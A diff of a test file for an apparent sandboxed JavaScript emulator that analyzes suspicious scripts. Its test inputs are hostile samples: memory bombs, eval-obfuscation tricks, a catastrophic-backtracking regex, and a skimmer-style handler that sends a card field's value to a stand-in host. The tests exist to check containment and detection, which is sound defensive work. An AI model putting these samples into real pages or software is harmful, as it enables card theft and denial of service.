@@ -44,10 +44,54 @@ test('an infinite loop is stopped and what happened before it is kept', async ()
   assert.deepEqual(kinds(result), ['fetch']);
 });
 
-test('a memory bomb is stopped without taking the host down', async () => {
-  const result = await emulate('var a = []; fetch("https://c.example.net/before"); while (true) a.push("x".repeat(1 << 20) + a.length);', { timeoutMs: 3000 });
-  assert.ok(['memory', 'timeout', 'error'].includes(result.stopped), result.stopped);
-  assert.deepEqual(kinds(result), ['fetch']);
+for (const [label, bomb] of [
+  ['megabyte strings', 'while (true) a.push("x".repeat(1 << 20) + a.length);'],
+  ['small arrays', 'while (true) a.push(new Array(1000).fill(a.length));'],
+  ['typed arrays', 'while (true) a.push(new Uint8Array(1 << 22));'],
+]) {
+  test(`a memory bomb of ${label} is stopped by the memory cap, not by the clock`, async () => {
+    const before = process.memoryUsage().rss;
+    const started = Date.now();
+    const result = await emulate(`var a = []; fetch("https://c.example.net/before"); ${bomb}`, { timeoutMs: 8000 });
+    assert.equal(result.stopped, 'memory');
+    assert.ok(Date.now() - started < 4000, `took ${Date.now() - started}ms`);
+    assert.ok(process.memoryUsage().rss - before < 400 * 1024 * 1024, `grew ${Math.round((process.memoryUsage().rss - before) / 1048576)} MiB`);
+    assert.deepEqual(kinds(result), ['fetch']);
+  });
+}
+
+test('a guest cannot fake a timeout, and a crash is reported as a crash', async () => {
+  const result = await emulate('fetch("https://c.example.net/1"); throw new Error("interrupted");');
+  assert.equal(result.stopped, 'error');
+  assert.match(result.diagnostics[0], /interrupted/);
+  const pair = await emulate(['throw new Error("out of memory")', 'fetch("https://c.example.net/second")']);
+  assert.deepEqual(kinds(pair), ['fetch']);
+  assert.equal(pair.stopped, 'error');
+});
+
+test('eval keeps its meaning: direct calls see local variables, indirect ones do not', async () => {
+  const result = await emulate(`
+    (function () { var host = "c.example.net"; eval('fetch("https://" + host + "/direct")'); })();
+    (function () { var host = "c.example.net"; var e = eval; e('fetch("https://" + host + "/alias")'); })();
+    window['ev' + 'al']('fetch("https://c.example.net/window")');
+    (0, eval)('eval(\\'fetch("https://c.example.net/nested")\\')');
+    var o = { eval: function (x) { return x; } }; o.eval('fetch("https://c.example.net/not-eval")');
+  `);
+  const urls = result.events.filter((event) => event.kind === 'fetch').map((event) => event.url);
+  // The aliased call runs in global scope, where "host" does not exist: the gap is shown, not papered over.
+  assert.deepEqual(urls, ['https://c.example.net/direct', 'https://{unknown:host}/alias', 'https://c.example.net/window', 'https://c.example.net/nested']);
+  const codes = result.events.filter((event) => event.kind === 'eval').map((event) => event.code);
+  assert.equal(codes.length, 5);
+  assert.ok(codes.includes('fetch("https://c.example.net/nested")'));
+});
+
+test('window answers undefined for names nothing defined, bare names get a stand-in', async () => {
+  const result = await emulate(`
+    if (!window.jQuery) fetch('https://c.example.net/load-jquery');
+    window.dataLayer = window.dataLayer || []; dataLayer.push(1);
+    fetch('https://c.example.net/' + typeof window.process + typeof self.require + dataLayer.length);
+  `);
+  assert.deepEqual(result.events.map((event) => event.url), ['https://c.example.net/load-jquery', 'https://c.example.net/undefinedundefined1']);
 });
 
 test('runaway recursion and endless recording are bounded', async () => {
@@ -93,7 +137,7 @@ test('browser behaviour is recorded: requests, sockets, beacons, markup, redirec
 
 test('a script that expects a full browser does not stop at the first missing API', async () => {
   const result = await emulate(`
-    window.jQuery(document).ready(function () { fetch('https://c.example.net/ready'); });
+    jQuery(document).ready(function () { fetch('https://c.example.net/ready'); });
     document.querySelector('#pay').addEventListener('click', function () { fetch('https://c.example.net/click?v=' + document.querySelector('#card').value); });
     document.addEventListener('DOMContentLoaded', function () { fetch('https://c.example.net/loaded'); });
     someUndefinedLibrary.init({ a: 1 }).then(function () {}).whatever.deeper();
@@ -153,4 +197,16 @@ test('the CLI runs emulation only when asked, in a thread it can kill', () => {
   const loop = run(['analyze', '-', '--json', '--emulate'], 'fetch("https://c.example.net/a"); for (;;) {}');
   assert.equal(loop.status, 0, loop.stderr);
   assert.equal(JSON.parse(loop.stdout).emulation.stopped, 'timeout');
+});
+
+test('the CLI ends a sandbox whose interpreter does not come back, and still reports', () => {
+  // One native call that never polls the deadline: a regular expression with catastrophic backtracking.
+  const stuck = 'fetch("https://c.example.net/a"); /^(a+)+$/.test("a".repeat(64) + "!");';
+  const started = Date.now();
+  const result = spawnSync(process.execPath, [cli, 'analyze', '-', '--json', '--emulate', '--emulate-ms', '300'], { input: stuck, encoding: 'utf8', timeout: 30000 });
+  assert.equal(result.status, 0, result.stderr);
+  const report = JSON.parse(result.stdout);
+  assert.ok(['killed', 'timeout'].includes(report.emulation.stopped), report.emulation.stopped);
+  assert.ok(Date.now() - started < 12000);
+  assert.ok(report.findings.some((finding) => finding.id === 'network-request'));
 });
